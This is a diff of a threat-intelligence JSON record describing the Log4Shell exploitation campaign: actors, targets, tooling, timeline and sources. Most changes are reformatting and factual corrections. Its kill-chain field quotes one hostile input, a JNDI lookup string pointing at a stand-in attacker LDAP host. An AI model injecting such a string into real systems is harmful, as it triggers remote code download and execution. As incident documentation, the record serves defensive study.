@@ -1,7 +1,12 @@
 {
   "id": "log4shell-2021",
   "name": "Log4Shell (Apache Log4j) exploitation wave",
-  "aliases": ["Log4Shell", "Log4j vulnerability", "CVE-2021-44228 exploitation", "LogJam (informal)"],
+  "aliases": [
+    "Log4Shell",
+    "Log4j vulnerability",
+    "CVE-2021-44228 exploitation",
+    "LogJam (informal)"
+  ],
   "summary": "Log4Shell is a remote-code-execution flaw in Apache Log4j 2, an open-source Java logging library embedded in hundreds of millions of devices and applications, in which a crafted string logged by the application triggers a JNDI lookup that loads attacker code. Within hours of its public disclosure on 9 December 2021 it was mass-exploited by cryptominers and botnets, then by ransomware crews and state actors from China, Iran and North Korea. It is modelled here as a global exploitation campaign rather than a single attack.",
   "why_it_matters": "The archetypal open-source dependency crisis: a volunteer-maintained library flaw with trivial exploitation and near-universal reach. It produced the US Cyber Safety Review Board's first report, which judged Log4Shell an 'endemic vulnerability' likely to be exploited for a decade, and accelerated SBOM and open-source security funding efforts.",
   "dates": {
@@ -11,13 +16,21 @@
     "disclosed": "2021-12-09",
     "precision": "day"
   },
-  "categories": ["supply-chain", "espionage", "ransomware"],
+  "categories": [
+    "supply-chain",
+    "espionage",
+    "ransomware"
+  ],
   "attribution": {
     "actors": [
       {
         "id": "apt35",
         "name": "APT35 / Charming Kitten (Phosphorus)",
-        "aliases": ["Phosphorus", "Mint Sandstorm", "TA453"],
+        "aliases": [
+          "Phosphorus",
+          "Mint Sandstorm",
+          "TA453"
+        ],
         "type": "nation-state",
         "sponsor_country": "IR",
         "mitre_group": "G0059"
@@ -26,7 +39,7 @@
         "id": "aquatic-panda",
         "name": "Aquatic Panda",
         "aliases": [],
-        "type": "state-affiliated",
+        "type": "nation-state",
         "sponsor_country": "CN",
         "mitre_group": "G0143"
       },
@@ -53,42 +66,139 @@
       }
     ],
     "confidence": "high",
-    "attributed_by": ["Microsoft", "CrowdStrike", "Check Point", "Cisco Talos", "CISA/FBI", "Mandiant"],
-    "motive": ["espionage", "financial"],
-    "notes": "No single actor: the vulnerability was exploited by many. Microsoft reported HAFNIUM, PHOSPHORUS (APT35) and North Korean and Turkish actors; CrowdStrike caught Aquatic Panda at a large academic institution; Check Point documented APT35's CharmPower toolkit; Talos tied Lazarus/Andariel to Log4Shell exploitation of VMware Horizon (2022-2023); CISA/FBI reported Iranian state actors breaching a US federal agency via Log4Shell in VMware Horizon (AA22-320A). Conti and Khonsari/other ransomware used it for initial access."
+    "attributed_by": [
+      "Microsoft",
+      "CrowdStrike",
+      "Check Point",
+      "Cisco Talos",
+      "CISA/FBI",
+      "Mandiant"
+    ],
+    "motive": [
+      "espionage",
+      "financial"
+    ],
+    "notes": "No single actor: the vulnerability was exploited by many. Microsoft reported HAFNIUM (against virtualization infrastructure), PHOSPHORUS (APT35) and nation-state groups from North Korea and Turkey; CrowdStrike caught Aquatic Panda at a large academic institution; Check Point documented APT35's CharmPower toolkit; Talos tied Lazarus/Andariel to Log4Shell exploitation of VMware Horizon (2022-2023); CISA/FBI reported Iranian state actors breaching a US federal agency via Log4Shell in VMware Horizon (AA22-320A). Conti and Khonsari/other ransomware used it for initial access."
   },
   "geography": {
-    "origin_countries": ["CN", "IR", "KP"],
+    "origin_countries": [
+      "CN",
+      "IR",
+      "KP"
+    ],
     "target_countries": [
-      {"country": "US", "role": "secondary", "note": "Federal civilian agency breached by Iranian actors via VMware Horizon."},
-      {"country": "BE", "role": "collateral", "note": "Belgian Ministry of Defence network hit via Log4j in December 2021."}
+      {
+        "country": "US",
+        "role": "secondary",
+        "note": "Federal civilian agency breached by Iranian actors via VMware Horizon."
+      },
+      {
+        "country": "BE",
+        "role": "collateral",
+        "note": "Belgian Ministry of Defence network hit via Log4j in December 2021."
+      }
     ],
     "countries_affected_count": null,
     "global": true
   },
   "targets": {
-    "sectors": ["technology", "government", "education-research", "internet-services", "military-defense", "energy-electric", "manufacturing", "consumer"],
+    "sectors": [
+      "technology",
+      "government",
+      "education-research",
+      "internet-services",
+      "military-defense",
+      "energy-electric",
+      "manufacturing",
+      "consumer"
+    ],
     "organizations": [
-      {"name": "Belgian Ministry of Defence", "country": "BE", "sector": "military-defense", "impact": "Parts of network shut down after Log4j exploitation."},
-      {"name": "US Federal Civilian Executive Branch agency (unnamed)", "country": "US", "sector": "government", "impact": "Iranian actors installed XMRig and credential harvesters via unpatched VMware Horizon (AA22-320A)."}
+      {
+        "name": "Belgian Ministry of Defence",
+        "country": "BE",
+        "sector": "military-defense",
+        "impact": "Parts of network shut down after Log4j exploitation."
+      },
+      {
+        "name": "US Federal Civilian Executive Branch agency (unnamed)",
+        "country": "US",
+        "sector": "government",
+        "impact": "Iranian actors installed XMRig and credential harvesters via unpatched VMware Horizon (AA22-320A)."
+      }
     ],
     "critical_infrastructure": true
   },
-  "layers": ["software-supply-chain", "web-application", "enterprise-application", "network-edge", "cloud-saas", "iot-embedded"],
+  "layers": [
+    "software-supply-chain",
+    "web-application",
+    "enterprise-application",
+    "network-edge",
+    "cloud-saas",
+    "iot-embedded"
+  ],
   "kill_chain": {
-    "initial_access": ["Attacker-controlled string such as ${jndi:ldap://attacker/a} injected into any logged field (HTTP headers, usernames, chat messages) causing Log4j to fetch and execute a remote Java class", "Exploitation of exposed products embedding Log4j, notably VMware Horizon, VMware vCenter, Apache Solr, Minecraft servers"],
-    "propagation": ["Botnets (Mirai variants, Muhstik) self-propagating via scanning", "Post-exploitation with Cobalt Strike and web shells"],
-    "persistence": ["Web shells in VMware Horizon/Tomcat", "Scheduled tasks and new local accounts"],
-    "payload_effect": ["Cryptomining (XMRig)", "Espionage implants", "Ransomware deployment", "Credential theft (LSASS dumping)"],
-    "mitre_techniques": ["T1190", "T1059.001", "T1105", "T1505.003", "T1496", "T1003.001", "T1486"]
+    "initial_access": [
+      "Attacker-controlled string such as ${jndi:ldap://attacker/a} injected into any logged field (HTTP headers, usernames, chat messages) causing Log4j to fetch and execute a remote Java class",
+      "Exploitation of exposed products embedding Log4j, notably VMware Horizon, VMware vCenter, Apache Solr, Minecraft servers"
+    ],
+    "propagation": [
+      "Botnets (Mirai variants, Muhstik) self-propagating via scanning",
+      "Post-exploitation with Cobalt Strike and web shells"
+    ],
+    "persistence": [
+      "Web shells in VMware Horizon/Tomcat",
+      "Scheduled tasks and new local accounts"
+    ],
+    "payload_effect": [
+      "Cryptomining (XMRig)",
+      "Espionage implants",
+      "Ransomware deployment",
+      "Credential theft (LSASS dumping)"
+    ],
+    "mitre_techniques": [
+      "T1190",
+      "T1059.001",
+      "T1105",
+      "T1505.003",
+      "T1496",
+      "T1003.001",
+      "T1486"
+    ]
   },
   "tooling": {
     "malware": [
-      {"id": "charmpower", "name": "CharmPower", "kind": "rat-backdoor", "role": "APT35 modular PowerShell backdoor delivered via Log4j"},
-      {"id": "xmrig", "name": "XMRig", "kind": "legit-tool-abused", "role": "Cryptominer deployed by many actors incl. Iranian state actors in US agency"},
-      {"id": "cobalt-strike", "name": "Cobalt Strike", "kind": "framework", "role": "Post-exploitation", "mitre_software": "S0154"},
-      {"id": "khonsari", "name": "Khonsari ransomware", "kind": "ransomware", "role": "Early ransomware delivered via Log4Shell"},
-      {"id": "mimikatz", "name": "Mimikatz", "kind": "credential-stealer", "role": "Credential harvesting post-exploitation", "mitre_software": "S0002"},
+      {
+        "id": "charmpower",
+        "name": "CharmPower",
+        "kind": "rat-backdoor",
+        "role": "APT35 modular PowerShell backdoor delivered via Log4j"
+      },
+      {
+        "id": "xmrig",
+        "name": "XMRig",
+        "kind": "legit-tool-abused",
+        "role": "Cryptominer deployed by many actors incl. Iranian state actors in US agency"
+      },
+      {
+        "id": "cobalt-strike",
+        "name": "Cobalt Strike",
+        "kind": "framework",
+        "role": "Post-exploitation",
+        "mitre_software": "S0154"
+      },
+      {
+        "id": "khonsari",
+        "name": "Khonsari ransomware",
+        "kind": "ransomware",
+        "role": "Early ransomware delivered via Log4Shell"
+      },
+      {
+        "id": "mimikatz",
+        "name": "Mimikatz",
+        "kind": "credential-stealer",
+        "role": "Credential harvesting post-exploitation",
+        "mitre_software": "S0002"
+      },
       {
         "id": "jndi-exploit-kit",
         "name": "Public JNDI exploit kits (JNDIExploit, JNDI-Injection-Exploit)",
@@ -127,10 +237,34 @@
       }
     ],
     "vulnerabilities": [
-      {"id": "CVE-2021-44228", "name": "Log4Shell", "vendor": "Apache Software Foundation", "product": "Log4j 2", "zero_day": true},
-      {"id": "CVE-2021-45046", "name": "Log4j incomplete fix (Thread Context lookup RCE)", "vendor": "Apache Software Foundation", "product": "Log4j 2", "zero_day": false},
-      {"id": "CVE-2021-45105", "name": "Log4j recursive lookup DoS", "vendor": "Apache Software Foundation", "product": "Log4j 2", "zero_day": false},
-      {"id": "CVE-2021-44832", "name": "Log4j JDBC Appender RCE", "vendor": "Apache Software Foundation", "product": "Log4j 2", "zero_day": false}
+      {
+        "id": "CVE-2021-44228",
+        "name": "Log4Shell",
+        "vendor": "Apache Software Foundation",
+        "product": "Log4j 2",
+        "zero_day": false
+      },
+      {
+        "id": "CVE-2021-45046",
+        "name": "Log4j incomplete fix (Thread Context lookup RCE)",
+        "vendor": "Apache Software Foundation",
+        "product": "Log4j 2",
+        "zero_day": false
+      },
+      {
+        "id": "CVE-2021-45105",
+        "name": "Log4j recursive lookup DoS",
+        "vendor": "Apache Software Foundation",
+        "product": "Log4j 2",
+        "zero_day": false
+      },
+      {
+        "id": "CVE-2021-44832",
+        "name": "Log4j JDBC Appender RCE",
+        "vendor": "Apache Software Foundation",
+        "product": "Log4j 2",
+        "zero_day": false
+      }
     ],
     "infrastructure_notes": "Reported privately to Apache on 24 November 2021 by Chen Zhaojun of Alibaba Cloud Security; a proof of concept leaked on GitHub and Minecraft communities around 9 December. China's MIIT later suspended Alibaba Cloud from an information-sharing partnership for not reporting to the government first."
   },
@@ -158,7 +292,14 @@
     ]
   },
   "severity": {
-    "dimensions": {"economic": 3, "physical": 0, "scale": 5, "societal": 1, "strategic": 3, "novelty": 2},
+    "dimensions": {
+      "economic": 3,
+      "physical": 0,
+      "scale": 5,
+      "societal": 1,
+      "strategic": 3,
+      "novelty": 2
+    },
     "rationale": "Economic 3: global remediation cost certainly >$100M but unmeasured, and few large confirmed loss events. Physical 0. Scale 5: vulnerable library present in hundreds of millions of systems worldwide; global exploitation. Societal 1: few public-facing service disruptions. Strategic 3: first CSRB review, CISA emergency directive, US FTC warnings, Chinese government sanctioning of Alibaba Cloud; SBOM and OSS funding push. Novelty 2: trivially exploitable injection, notable for ubiquity rather than technique."
   },
   "response": {
@@ -173,16 +314,46 @@
     "takedowns": []
   },
   "timeline": [
-    {"date": "2021-11-24", "event": "Alibaba Cloud's Chen Zhaojun reports the flaw to Apache."},
-    {"date": "2021-12-01", "event": "Earliest exploitation evidence (Cloudflare telemetry)."},
-    {"date": "2021-12-09", "event": "Public PoC and disclosure; Log4j 2.15.0 released."},
-    {"date": "2021-12-11", "event": "CISA guidance; Microsoft reports cryptominer and state actor exploitation."},
-    {"date": "2021-12-17", "event": "CISA ED 22-02."},
-    {"date": "2021-12-29", "event": "CrowdStrike reports Aquatic Panda exploitation at an academic institution."},
-    {"date": "2022-01-11", "event": "Check Point reports APT35 CharmPower via Log4j."},
-    {"date": "2022-07-11", "event": "CSRB publishes 'Review of the December 2021 Log4j Event'."},
-    {"date": "2022-11-16", "event": "CISA/FBI AA22-320A: Iranian actors compromised federal agency via Log4Shell."},
-    {"date": "2023-12-11", "event": "Talos: Lazarus 'Operation Blacksmith' still using Log4Shell for access."}
+    {
+      "date": "2021-11-24",
+      "event": "Alibaba Cloud's Chen Zhaojun reports the flaw to Apache."
+    },
+    {
+      "date": "2021-12-01",
+      "event": "Earliest known exploitation: activity consistent with testing of the Alibaba proof-of-concept payload (CSRB)."
+    },
+    {
+      "date": "2021-12-09",
+      "event": "Public PoC and disclosure; Log4j 2.15.0 released."
+    },
+    {
+      "date": "2021-12-11",
+      "event": "CISA guidance; Microsoft reports cryptominer and state actor exploitation."
+    },
+    {
+      "date": "2021-12-17",
+      "event": "CISA ED 22-02."
+    },
+    {
+      "date": "2021-12-29",
+      "event": "CrowdStrike reports Aquatic Panda exploitation at an academic institution."
+    },
+    {
+      "date": "2022-01-11",
+      "event": "Check Point reports APT35 CharmPower via Log4j."
+    },
+    {
+      "date": "2022-07-11",
+      "event": "CSRB publishes 'Review of the December 2021 Log4j Event'."
+    },
+    {
+      "date": "2022-11-16",
+      "event": "CISA/FBI AA22-320A: Iranian actors compromised federal agency via Log4Shell."
+    },
+    {
+      "date": "2023-12-11",
+      "event": "Talos: Lazarus 'Operation Blacksmith' still using Log4Shell for access."
+    }
   ],
   "relations": [],
   "notable_facts": [
@@ -191,25 +362,100 @@
     "Two years after disclosure, a large share of Log4j downloads were still vulnerable versions, according to Sonatype and others."
   ],
   "disputed": [
-    "Actual harm relative to hype: CSRB found few significant confirmed attacks on critical infrastructure despite the panic.",
-    "Earliest exploitation date: some telemetry suggests activity before 9 December."
+    "Actual harm relative to hype: CSRB found few significant confirmed attacks on critical infrastructure despite the panic."
   ],
   "sources": [
-    {"title": "Review of the December 2021 Log4j Event", "publisher": "Cyber Safety Review Board (CISA)", "url": "https://www.cisa.gov/sites/default/files/publications/CSRB-Report-on-Log4-July-11-2022_508.pdf", "type": "government", "date": "2022-07-11", "supports": ["impact", "response.policy_changes", "timeline"]},
-    {"title": "Apache Log4j Vulnerability Guidance", "publisher": "CISA", "url": "https://www.cisa.gov/news-events/news/apache-log4j-vulnerability-guidance", "type": "government", "supports": ["tooling.vulnerabilities"]},
-    {"title": "Apache Log4j Security Vulnerabilities", "publisher": "Apache Software Foundation", "url": "https://logging.apache.org/log4j/2.x/security.html", "type": "standards-body", "supports": ["tooling.vulnerabilities"]},
-    {"title": "Guidance for preventing, detecting, and hunting for exploitation of the Log4j 2 vulnerability", "publisher": "Microsoft", "url": "https://www.microsoft.com/en-us/security/blog/2021/12/11/guidance-for-preventing-detecting-and-hunting-for-cve-2021-44228-log4j-2-exploitation/", "type": "vendor-report", "date": "2021-12-11", "supports": ["attribution"]},
-    {"title": "OverWatch Exposes AQUATIC PANDA in Possession of Log4Shell Exploit Tools", "publisher": "CrowdStrike", "url": "https://www.crowdstrike.com/blog/overwatch-exposes-aquatic-panda-in-possession-of-log-4-shell-exploit-tools/", "type": "vendor-report", "date": "2021-12-29", "supports": ["attribution"]},
-    {"title": "APT35 exploits Log4j vulnerability to distribute new modular PowerShell toolkit", "publisher": "Check Point Research", "url": "https://research.checkpoint.com/2022/apt35-exploits-log4j-vulnerability-to-distribute-new-modular-powershell-toolkit/", "type": "vendor-report", "date": "2022-01-11", "supports": ["attribution", "tooling.malware"]},
-    {"title": "Iranian Government-Sponsored APT Actors Compromise Federal Network, Deploy Crypto Miner, Credential Harvester (AA22-320A)", "publisher": "CISA / FBI", "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa22-320a", "type": "government", "date": "2022-11-16", "supports": ["targets.organizations", "attribution"]},
-    {"title": "Operation Blacksmith: Lazarus targets organizations worldwide using novel Telegram-based malware written in DLang", "publisher": "Cisco Talos", "url": "https://blog.talosintelligence.com/lazarus_new_rats_dlang_and_telegram/", "type": "vendor-report", "date": "2023-12-11", "supports": ["attribution"]}
+    {
+      "title": "Review of the December 2021 Log4j Event",
+      "publisher": "Cyber Safety Review Board (CISA)",
+      "url": "https://www.cisa.gov/sites/default/files/publications/CSRB-Report-on-Log4-July-11-2022_508.pdf",
+      "type": "government",
+      "date": "2022-07-11",
+      "supports": [
+        "impact",
+        "response.policy_changes",
+        "timeline"
+      ]
+    },
+    {
+      "title": "Apache Log4j Vulnerability Guidance",
+      "publisher": "CISA",
+      "url": "https://www.cisa.gov/news-events/news/apache-log4j-vulnerability-guidance",
+      "type": "government",
+      "supports": [
+        "tooling.vulnerabilities"
+      ]
+    },
+    {
+      "title": "Apache Log4j Security Vulnerabilities",
+      "publisher": "Apache Software Foundation",
+      "url": "https://logging.apache.org/log4j/2.x/security.html",
+      "type": "standards-body",
+      "supports": [
+        "tooling.vulnerabilities"
+      ]
+    },
+    {
+      "title": "Guidance for preventing, detecting, and hunting for exploitation of the Log4j 2 vulnerability",
+      "publisher": "Microsoft",
+      "url": "https://www.microsoft.com/en-us/security/blog/2021/12/11/guidance-for-preventing-detecting-and-hunting-for-cve-2021-44228-log4j-2-exploitation/",
+      "type": "vendor-report",
+      "date": "2021-12-11",
+      "supports": [
+        "attribution"
+      ]
+    },
+    {
+      "title": "OverWatch Exposes AQUATIC PANDA in Possession of Log4Shell Exploit Tools",
+      "publisher": "CrowdStrike",
+      "url": "https://www.crowdstrike.com/blog/overwatch-exposes-aquatic-panda-in-possession-of-log-4-shell-exploit-tools/",
+      "type": "vendor-report",
+      "date": "2021-12-29",
+      "supports": [
+        "attribution"
+      ]
+    },
+    {
+      "title": "APT35 exploits Log4j vulnerability to distribute new modular PowerShell toolkit",
+      "publisher": "Check Point Research",
+      "url": "https://research.checkpoint.com/2022/apt35-exploits-log4j-vulnerability-to-distribute-new-modular-powershell-toolkit/",
+      "type": "vendor-report",
+      "date": "2022-01-11",
+      "supports": [
+        "attribution",
+        "tooling.malware"
+      ]
+    },
+    {
+      "title": "Iranian Government-Sponsored APT Actors Compromise Federal Network, Deploy Crypto Miner, Credential Harvester (AA22-320A)",
+      "publisher": "CISA / FBI",
+      "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa22-320a",
+      "type": "government",
+      "date": "2022-11-16",
+      "supports": [
+        "targets.organizations",
+        "attribution"
+      ]
+    },
+    {
+      "title": "Operation Blacksmith: Lazarus targets organizations worldwide using novel Telegram-based malware written in DLang",
+      "publisher": "Cisco Talos",
+      "url": "https://blog.talosintelligence.com/lazarus_new_rats_dlang_and_telegram/",
+      "type": "vendor-report",
+      "date": "2023-12-11",
+      "supports": [
+        "attribution"
+      ]
+    }
   ],
   "data_quality": {
     "confidence": "medium",
-    "gaps": ["No aggregate count of compromised organisations", "No reliable economic estimate", "Belgian MoD details limited to press",
+    "gaps": [
+      "No aggregate count of compromised organisations",
+      "No reliable economic estimate",
+      "Belgian MoD details limited to press",
       "Log4Shell attack_chain is a composite of documented campaigns (CSRB, Microsoft, CrowdStrike, Check Point, CISA AA22-320A, Talos), not a single intrusion; per-actor stages are reported/confirmed only for the cited cases, and no aggregate count of compromised organisations exists.",
-      "The CISA Log4j guidance page (sources[1]) was not opened for this chain; Apache's page gives affected/fixed versions but not release dates or the formatMsgNoLookups / trustURLCodebase mitigations, so those are omitted.",
-      "The CSRB found no additional evidence of exploitation before the 9 Dec 2021 disclosure, so the 'zero_day: true' flag on CVE-2021-44228 in tooling reflects the Alibaba private report and public PoC preceding the fixed release, not confirmed earlier in-the-wild use."
+      "The CISA Log4j guidance page (sources[1]) was not opened for this chain; Apache's page gives affected/fixed versions but not release dates or the formatMsgNoLookups / trustURLCodebase mitigations, so those are omitted."
     ],
     "last_reviewed": "2026-11-30"
   },
